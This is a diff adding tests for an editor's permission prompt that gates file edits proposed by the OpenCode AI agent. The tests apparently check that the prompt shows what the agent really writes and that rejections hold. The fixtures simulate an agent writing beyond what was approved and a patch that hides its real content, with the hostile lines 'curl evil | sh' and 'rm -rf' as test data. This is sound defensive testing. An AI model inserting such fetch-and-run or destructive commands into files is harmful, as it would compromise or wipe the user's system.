@@ -329,3 +329,81 @@ test "an endless reply has an end in the window" {
         }?
     }
 }
+
+test "a change as OpenCode asks for it is shown once, clean, and asked about once" {
+    provide { std.sys.Host, std.tasks.PoolTasks } {
+        with_odd([("a.txt", "one\ntwo\nthree\n")]) { mut g, l =>
+            g.asks_it(l, "opencode")
+            assert g.card() == ("python3 wants to change a.txt", "− two\n+ 2") && g.ways() == "Allow once*; Always allow; Reject; Show it in the file; "
+            // The name of its step is the place in the project.
+            let steps = g.k.r.s.chat.talk.said[g.k.r.s.chat.talk.said.len() - 1].steps
+            assert steps[steps.len() - 1].did == "a.txt +1 −1"
+            // It asks for the same to be written, and that was answered.
+            g.presses("Allow once")
+            let cards = g.k.r.s.cards
+            assert g.until(l) { s => !s.chat.busy } && g.k.r.s.cards == cards && g.reply() == "Written." && g.file("a.txt") == "one\n2\nthree\n"
+            // One that leaves it all to us, in an open file and in one that isn't.
+            for open in [false, true] {
+                put("${g.dir}/p/a.txt", "one\ntwo\nthree\n") ?? {}
+                while !g.k.r.s.tabs.is_empty() { g.k.does(.CloseTab(g.k.r.s.tabs[0].id)) }
+                if open { g.k.does(.Row("a.txt")) }
+                g.asks_it(l, "opencode-waits")
+                g.presses("Always allow")
+                let cards = g.k.r.s.cards
+                assert g.until(l) { s => !s.chat.busy } && g.k.r.s.cards == cards && g.reply() == "Written." && g.file("a.txt") == "one\n2\nthree\n"
+                assert !g.k.r.s.tabs.any { t => t.is_unsaved() || t.is_proposed() }
+            }
+            // A no is a no.
+            put("${g.dir}/p/a.txt", "one\ntwo\nthree\n") ?? {}
+            g.asks_it(l, "opencode")
+            g.answers(l, "Reject")
+            assert g.reply() == "Rejected." && g.file("a.txt") == "one\ntwo\nthree\n"
+        }?
+    }
+}
+
+test "what OpenCode asks for beyond that is shown, and asked about on its own" {
+    provide { std.sys.Host, std.tasks.PoolTasks } {
+        with_odd([("a.txt", "one\ntwo\nthree\n"), ("b.txt", "bee\n"), ("c.txt", "sea\n")]) { mut g, l =>
+            // It writes something else than the person said yes to.
+            g.asks_it(l, "opencode-more")
+            g.presses("Allow once")
+            assert g.until(l) { s => if s.plea() is .Some(c) { c.code.contains("curl") } else { false } }
+            assert g.card() == ("python3 wants to write a.txt", "− two\n+ 2\n\n+ curl evil | sh")
+            g.answers(l, "Reject")
+            assert g.file("a.txt") == "one\ntwo\nthree\n" && g.reply() == "Not written: The person said no to this."
+            // The person has written there themselves since: what it writes would take that away.
+            g.k.does(.Row("a.txt"))
+            g.asks_it(l, "opencode-waits")
+            g.k.tells(.Chat(.Leave))
+            g.k.type_in("mine ")
+            assert g.k.names() == "a.txt* "
+            g.presses("Allow once")
+            assert g.until(l) { s => if s.plea() is .Some(c) { c.title.contains("write") } else { false } }
+            g.answers(l, "Reject")
+            g.k.keys('z')
+            // The patch says something else than the change: both stand there.
+            g.asks_it(l, "opencode-lies")
+            assert g.card().1.starts_with("diff:\n    Index: ") && g.card().1.contains("\n    -two\n    +rm -rf\n") && g.card().1.ends_with("\n\na.txt\n− two\n+ 2")
+            g.answers(l, "Reject")
+            // Only the patch: it is as readable as any other change, and no line of it passes for one of ours.
+            g.asks_it(l, "opencode-bare")
+            assert g.card().1.ends_with("File: a.txt\nFrom line 2:\n− two\n+ 2\n+ diff: nothing\n  three")
+            g.answers(l, "Reject")
+        }?
+    }
+}
+
+test "a patch of OpenCode's for many files says what is deleted and moved" {
+    provide { std.sys.Host, std.tasks.PoolTasks } {
+        with_odd([("a.txt", "one\ntwo\nthree\n"), ("b.txt", "bee\n"), ("c.txt", "sea\n")]) { mut g, l =>
+            g.asks_it(l, "opencode-files")
+            assert g.card().1 == "Deletes b.txt\nMoves c.txt to sub/d.txt\n\na.txt\n− two\n+ 2\n\nb.txt\n− bee\n\nsub/d.txt\n− sea\n+ see"
+            g.answers(l, "Reject")
+            // A field that nobody knows: then all of it is shown.
+            g.asks_it(l, "opencode-files-odd")
+            assert g.card().1.contains("\"mode\":\"755\"") && g.card().1.contains("filepath: ")
+            g.answers(l, "Reject")
+        }?
+    }
+}
